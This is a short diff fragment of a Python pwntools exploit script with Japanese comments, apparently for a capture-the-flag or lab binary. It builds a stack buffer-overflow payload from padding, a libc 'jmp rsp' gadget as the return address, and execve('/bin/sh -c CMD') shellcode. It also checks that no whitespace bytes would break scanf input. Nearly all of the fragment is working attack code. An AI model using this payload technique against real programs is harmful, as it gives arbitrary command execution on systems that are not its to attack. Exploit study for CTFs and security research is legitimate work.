@@ -55,14 +55,15 @@ def main():
     jmp_rsp = find_jmp_rsp(libc)
     log.info("jmp rsp   = %#x", jmp_rsp)
 
-    shellcode = asm(shellcraft.execve("/bin/sh", ["/bin/sh", "-c", CMD], 0))
+    with context.local(arch="amd64", os="linux"):
+        shellcode = asm(shellcraft.execve("/bin/sh", ["/bin/sh", "-c", CMD], 0))
 
     # 空白バイトが混じっていないか検査(混じると scanf %s でペイロードが切れる)
     bad = sorted({b for b in (p64(jmp_rsp) + shellcode) if b in WHITESPACE})
     if bad:
         log.error("ペイロードに空白バイトが含まれています: %r", bad)
 
-    payload = flat(
+    payload = flat_arch(
         b"A" * OFFSET,   # buf を埋めて保存RBPまで上書き
         p64(jmp_rsp),    # 戻りアドレス → jmp rsp
         shellcode,       # RSP が指す位置 = ここから実行される
